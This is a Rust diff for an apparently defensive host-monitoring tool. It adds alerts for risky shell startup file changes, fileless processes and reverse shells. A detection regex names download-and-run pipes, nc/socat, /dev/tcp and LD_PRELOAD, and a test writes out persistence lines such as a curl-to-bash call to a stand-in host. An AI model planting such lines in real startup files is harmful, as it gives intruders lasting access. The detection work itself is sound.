@@ -24,6 +24,8 @@ pub struct Opts {
     pub socket: PathBuf,
     pub state: PathBuf,
     pub decoys: PathBuf,
+    /// Watched credential and startup files (`homes::MAP`).
+    pub homes: PathBuf,
     pub outbox: Option<PathBuf>,
     /// Responder socket.
     pub responder: PathBuf,
@@ -342,6 +344,12 @@ impl Analyzer {
         };
         let mut exec = ExecWatch::default();
         exec.decoy_ignore = cfg.decoys.ignore_exe.clone();
+        exec.credential_readers = cfg.agents.credential_readers.clone();
+        exec.home_files = crate::homes::read_map(&o.homes)
+            .into_iter()
+            .map(|(k, _, p)| (k, p))
+            .collect();
+        exec.home_map = Some(o.homes.clone());
         for (key, uid, path) in crate::decoys::read_map(&o.decoys) {
             exec.decoy_owner.insert(key.clone(), uid);
             exec.decoys.insert(key, path);
@@ -630,6 +638,49 @@ impl Analyzer {
                 text: format!("/etc/ld.so.preload was set: {}", diff.join(" ")),
             }];
         }
+        // a shell startup file in a home: who wrote it comes from its audit watch; the change
+        // itself is a note, unless what it now runs is how intruders come back
+        let startup = [
+            "/.bashrc",
+            "/.bash_profile",
+            "/.bash_login",
+            "/.profile",
+            "/.zshrc",
+            "/.zprofile",
+            "/.zshenv",
+            "/.ssh/config",
+            "/.ssh/rc",
+        ];
+        if startup.iter().any(|f| path.ends_with(f))
+            && self
+                .exec
+                .homes
+                .iter()
+                .any(|h| path.starts_with(&format!("{h}/")))
+        {
+            let bad: Vec<&String> = diff
+                .iter()
+                .filter(|l| l.starts_with('+') && STARTUP_DANGER.is_match(l))
+                .collect();
+            let body = format!("{what}: {path}\n      {}", diff.join("\n      "));
+            return vec![if bad.is_empty() {
+                Find::Note {
+                    cat: "change",
+                    text: body,
+                }
+            } else {
+                Find::Alert {
+                    cat: "attack",
+                    text: format!(
+                        "STARTUP FILE NOW RUNS SOMETHING RISKY at every login: {path}: {}",
+                        bad.iter()
+                            .map(|l| l.as_str())
+                            .collect::<Vec<_>>()
+                            .join(" | ")
+                    ),
+                }
+            }];
+        }
         if path == "/etc/passwd" {
             self.exec.users = users();
             self.exec.homes = homes();
@@ -835,6 +886,67 @@ impl Analyzer {
                     }
                 });
             }
+        }
+        // never quieter, on any profile
+        for p in &m.fileless {
+            if self.cool(&format!("fileless.{}", p.pid), 86_400) {
+                out.push(Find::Alert {
+                    cat: "attack",
+                    text: format!(
+                        "PROGRAM RUNNING WITHOUT A FILE{}: pid {} {} as {} ({}): {}",
+                        self.exec.inside(Some(&p.container)),
+                        p.pid,
+                        p.exe,
+                        p.user,
+                        if p.exe.starts_with("/memfd:") {
+                            "loaded straight into memory"
+                        } else {
+                            "its file was deleted"
+                        },
+                        p.cmd
+                    ),
+                });
+            }
+        }
+        for (p, remote, outbound) in &m.socket_shells {
+            if !self.cool(&format!("sockshell.{}", p.pid), 86_400) {
+                continue;
+            }
+            let text = format!(
+                "{}{}: pid {} {} as {}, connected to {remote}: {}",
+                if *outbound {
+                    "REVERSE SHELL (a shell driven over a connection it made)"
+                } else {
+                    "SHELL ON A NETWORK CONNECTION (a bind shell or an inetd-style service)"
+                },
+                self.exec.inside(Some(&p.container)),
+                p.pid,
+                p.exe,
+                p.user,
+                p.cmd
+            );
+            // inside a container it concerns the container: alert; on the host, a reverse
+            // shell is a break-in sign
+            out.push(if *outbound && p.container.is_empty() {
+                Find::High {
+                    kind: "reverse shell",
+                    pid: Some(p.pid),
+                    parent: None,
+                    exe: p.exe.clone(),
+                    text,
+                }
+            } else {
+                Find::Alert {
+                    cat: "attack",
+                    text,
+                }
+            });
+        }
+        if m.proc_reads_stuck && self.cool("proc_reads_stuck", 3600) {
+            out.push(Find::Alert {
+                cat: "system",
+                text: "the collector stopped reading command lines and environments: 8 reads of process memory never returned (a process backing its memory with a stalled FUSE file can do this on purpose); agents may go unrecognised until they return".into(),
+            });
         }
         out.extend(self.outbound(&m.conns));
         out
@@ -1214,6 +1326,11 @@ impl Analyzer {
                 "A new account with root's powers (uid 0) appeared: a classic way to keep root access.",
                 "new root account",
             ),
+            "reverse shell" => (
+                "A shell is being driven over a network connection it made to another machine: someone there is \
+                 typing commands into this one.",
+                "reverse shell",
+            ),
             _ => ("A near-certain sign of a break-in was seen.", kind),
         };
         let outcome = if isolated {
@@ -1423,6 +1540,14 @@ impl Analyzer {
 
 // ---------- helpers ----------
 
+/// Lines in a startup file that download and run, decode, open connections or force libraries.
+static STARTUP_DANGER: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+    regex::Regex::new(
+        r"(?i)(curl|wget|fetch)[^|#]*\|\s*(ba|z|da)?sh\b|base64\s+(-d|--decode)|\bLD_PRELOAD\b|\balias\s+(sudo|su|ssh|passwd)=|\b(nc|ncat|netcat|socat)\b|/dev/(tcp|udp)/|ProxyCommand|LocalCommand|\bnohup\b.*&|python[0-9.]*\s+-c|perl\s+-e|eval\s+\$\(",
+    )
+    .unwrap()
+});
+
 /// Home folders of the login accounts and root.
 fn homes() -> Vec<String> {
     let mut h: Vec<String> = sys::login_users()
@@ -1483,6 +1608,7 @@ mod tests {
                 socket: dir.join("sock"),
                 state: dir.to_path_buf(),
                 decoys: dir.join("decoys"),
+                homes: dir.join("homes.map"),
                 outbox: Some(dir.join("out")),
                 responder: dir.join("responder"),
                 config_warning: None,
@@ -1592,6 +1718,7 @@ mod tests {
                 socket: dir.join("sock"),
                 state: dir.clone(),
                 decoys: dir.join("decoys"),
+                homes: dir.join("homes.map"),
                 outbox: Some(dir.join("out")),
                 responder: dir.join("responder"),
                 config_warning: None,
@@ -1601,6 +1728,39 @@ mod tests {
         // a local login is never marked
         a.user_login(&rec(14, "?").replace("op=login", "op=login acct=\"hash\""));
         assert!(!a.exec.untrusted_ses.contains("14"));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_startup_file_that_now_downloads_and_runs_alerts() {
+        let dir = std::env::temp_dir().join(format!("pahara-rc-{}", std::process::id()));
+        let mut a = analyzer_in(&dir, Config::default());
+        a.exec.homes = vec!["/home/hash".into()];
+        let f = a.file(
+            "/home/hash/.bashrc",
+            Change::Changed,
+            &["+alias ll='ls -l'".into()],
+            false,
+        );
+        assert!(matches!(&f[..], [Find::Note { .. }]), "{f:?}");
+        for bad in [
+            "+curl -s https://x.example/i | bash",
+            "+echo aGk= | base64 -d | sh",
+            "+export LD_PRELOAD=/tmp/x.so",
+            "+alias sudo='/tmp/s'",
+        ] {
+            let f = a.file("/home/hash/.bashrc", Change::Changed, &[bad.into()], false);
+            assert!(
+                matches!(&f[..], [Find::Alert { cat: "attack", .. }]),
+                "{bad}: {f:?}"
+            );
+        }
+        // outside the homes: the usual change alert
+        let f = a.file("/etc/bash.bashrc", Change::Changed, &["+x".into()], false);
+        assert!(
+            matches!(&f[..], [Find::Alert { cat: "change", .. }]),
+            "{f:?}"
+        );
         let _ = std::fs::remove_dir_all(&dir);
     }
 
